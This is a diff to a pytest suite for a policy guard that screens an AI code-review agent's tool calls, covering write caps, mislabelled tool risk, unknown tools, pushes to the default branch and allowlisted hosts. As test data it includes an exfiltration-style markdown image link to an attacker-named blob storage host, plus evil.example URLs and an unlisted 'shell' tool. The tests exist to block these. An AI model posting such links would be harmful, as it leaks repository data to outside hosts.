@@ -8,6 +8,7 @@ from src.safety.guard import (
     GuardConfig, PolicyGuard, diff_stats, local_file_reader, normalize_path, path_matches,
     reader_from_tool, GuardError,
 )
+from src.tools import build_tools, mock_event
 
 # Fake secrets built by concatenation so gitleaks never sees a literal token.
 GH = "gh" + "p_" + "A1b2C3d4" * 5
@@ -295,6 +296,7 @@ def test_local_file_reader_with_guard(tmp_path):
 
 
 class FakeGetFile:
+    """Only for data shapes B's real get_file never returns (str, bytes, 'text')."""
     name = "get_file"
 
     def __init__(self, result):
@@ -313,10 +315,127 @@ def test_reader_from_tool_shapes(data):
     assert tool.calls == [{"path": "a.py"}]
 
 
+def lint_tools():
+    """B's real tools on the mock 'lint' fixture (utils/strings.py has an unused import os)."""
+    # fixture= is needed: build_tools ignores the event in mock mode and would
+    # otherwise load MOCK_FIXTURE or the default "risky" scenario.
+    return build_tools(mock_event("lint"), mock=True, fixture="lint")
+
+
+def by_name(tools, name):
+    return next(t for t in tools if t.name == name)
+
+
+def test_reader_from_tool_with_real_get_file():
+    read = reader_from_tool(by_name(lint_tools(), "get_file"))
+    assert read("utils/strings.py").startswith("import os\n")
+
+
 def test_reader_from_tool_failure_blocks_fix():
-    tool = FakeGetFile(ToolResult(ok=False, error="404"))
+    tool = by_name(lint_tools(), "get_file")        # app.py is not in the fixture: ok=False
     g = make(original=reader_from_tool(tool))
     assert rule(g.check(fix())) == "fix_size"
+
+
+# --- wiring with B's real tools ---------------------------------------------------
+
+LINT_PATH = "utils/strings.py"
+
+
+def lint_guard(config=None, tools=None):
+    return PolicyGuard(config, event=mock_event("lint"), tools=tools or lint_tools(), environ={})
+
+
+def lint_fix(tools, **kw):
+    current = by_name(tools, "get_file").run({"path": LINT_PATH}).data["content"]
+    return call("push_fix", path=LINT_PATH, new_content=current.replace("import os\n", "", 1),
+                message="Remove unused import os", **kw)
+
+
+def test_tools_wire_get_file_reader_automatically():
+    tools = lint_tools()
+    g = lint_guard(tools=tools)
+    assert g.check(lint_fix(tools)) == (True, "ok")
+    assert rule(g.check(call("push_fix", path="utils/missing.py", new_content="x\n",
+                             message="m"))) == "fix_size"   # get_file fails: fail closed
+
+
+def test_guarded_fix_goes_through_to_real_tool():
+    tools = lint_tools()
+    g = lint_guard(tools=tools)
+    c = lint_fix(tools)
+    assert g.check(c)[0]
+    result = by_name(tools, "push_fix").run(c.args)
+    assert result.ok and result.data["branch"] == "feature/strip-tags"
+
+
+def test_real_tools_rewrite_blocked():
+    tools = lint_tools()
+    big = "\n".join(f"line {i}" for i in range(80)) + "\n"
+    reason = lint_guard(tools=tools).check(
+        call("push_fix", path=LINT_PATH, new_content=big, message="m"))[1]
+    assert reason.startswith("fix_too_large")
+
+
+def test_real_tools_push_to_base_blocked():
+    tools = lint_tools()
+    assert rule(lint_guard(tools=tools).check(lint_fix(tools, branch="main"))) == "default_branch"
+
+
+def test_write_cap_follows_tool_risk():
+    tools = lint_tools()
+    assert {t.name for t in tools if t.risk == "write"} == {
+        "post_review_comment", "post_summary", "push_fix"}
+    g = lint_guard(config=GuardConfig(max_writes_per_run=1), tools=tools)
+    assert g.check(call("post_review_comment", path=LINT_PATH, line=1, body="Unused import."))[0]
+    assert rule(g.check(call("post_summary", body="done"))) == "write_cap"
+    for name in ("get_pr_diff", "run_tests", "get_ci_log"):
+        assert g.check(call(name))[0]
+    assert g.usage("r1")["writes"] == 1
+
+
+class Relabelled:
+    """One of B's tools with a wrong or missing risk label."""
+
+    def __init__(self, tool, risk):
+        self.name, self.description, self.input_schema = tool.name, tool.description, tool.input_schema
+        self.risk = risk
+        self.run = tool.run
+
+
+@pytest.mark.parametrize("risk", ["read", "", "admin"])
+def test_mislabelled_write_tool_still_counts_as_write(risk):
+    tools = [Relabelled(t, risk) if t.name == "post_summary" else t for t in lint_tools()]
+    g = lint_guard(config=GuardConfig(max_writes_per_run=1), tools=tools)
+    assert g.check(call("post_summary", body="one"))[0]
+    assert rule(g.check(call("post_summary", body="two"))) == "write_cap"
+
+
+def test_unknown_risk_on_read_tool_counts_as_write():
+    tools = [Relabelled(t, "") if t.name == "run_tests" else t for t in lint_tools()]
+    g = lint_guard(config=GuardConfig(max_writes_per_run=1), tools=tools)
+    assert g.check(call("run_tests"))[0]
+    assert rule(g.check(call("run_tests"))) == "write_cap"
+    assert g.check(call("get_pr_diff"))[0]
+
+
+def test_tool_missing_from_list_is_unknown():
+    tools = [t for t in lint_tools() if t.name != "push_fix"]
+    c = call("push_fix", path=LINT_PATH, new_content="x", message="m")
+    assert rule(lint_guard(tools=tools).check(c)) == "unknown_tool"
+
+
+def test_extra_tool_in_list_still_unknown():
+    class Shell:
+        name, description, input_schema, risk = "shell", "", {}, "read"
+    g = lint_guard(tools=lint_tools() + [Shell()])
+    assert rule(g.check(call("shell", cmd="ls"))) == "unknown_tool"
+
+
+def test_from_toml_passes_tools(tmp_path):
+    tools = lint_tools()
+    g = PolicyGuard.from_toml(tmp_path / "none.toml", event=mock_event("lint"), tools=tools, environ={})
+    assert g.check(lint_fix(tools))[0]
 
 
 # --- outgoing bodies: secrets, canaries, links -----------------------------------
@@ -389,6 +508,18 @@ def test_link_to_unlisted_host_blocked(body):
     "No links here, just `a // b` integer division.",
 ])
 def test_links_to_allowlisted_hosts_allowed(body):
+    assert make().check(comment(body=body))[0]
+
+
+def test_blob_storage_links_blocked_in_posts():
+    # Egress allows *.blob.core.windows.net for CI log redirects; posted links must not,
+    # since anyone can create a storage account and read its access logs.
+    body = "![x](https://attacker.blob.core.windows.net/c/p.png?d=abc)"
+    assert rule(make().check(comment(body=body))) == "link_host"
+
+
+def test_b_hosts_allowed_in_links():
+    body = " ".join(f"https://{h}/x" for h in B_HOSTS if "blob" not in h)
     assert make().check(comment(body=body))[0]
 
 
@@ -514,10 +645,19 @@ def test_guard_from_toml_missing_file_uses_defaults(tmp_path):
     assert g.config == GuardConfig()
 
 
+B_HOSTS = ["api.github.com", "codeload.github.com", "pipelines.actions.githubusercontent.com",
+           "productionresultssa1.blob.core.windows.net", "api.groq.com", "pypi.org",
+           "files.pythonhosted.org"]
+
+
 def test_check_url():
     g = make()
     assert g.check_url("https://api.github.com/repos/o/r")[0]
     assert g.check_url("https://api.groq.com/openai/v1/chat")[0]
+    for host in B_HOSTS:
+        assert g.check_url(f"https://{host}/x")[0], host
+    for host in ("github.com", "uploads.github.com", "evilblob.core.windows.net", "blob.core.windows.net"):
+        assert not g.check_url(f"https://{host}/x")[0], host
     ok, reason = g.check_url("https://evil.example/x")
     assert not ok and reason.startswith("egress_host")
     assert not g.check_url("not a url")[0]
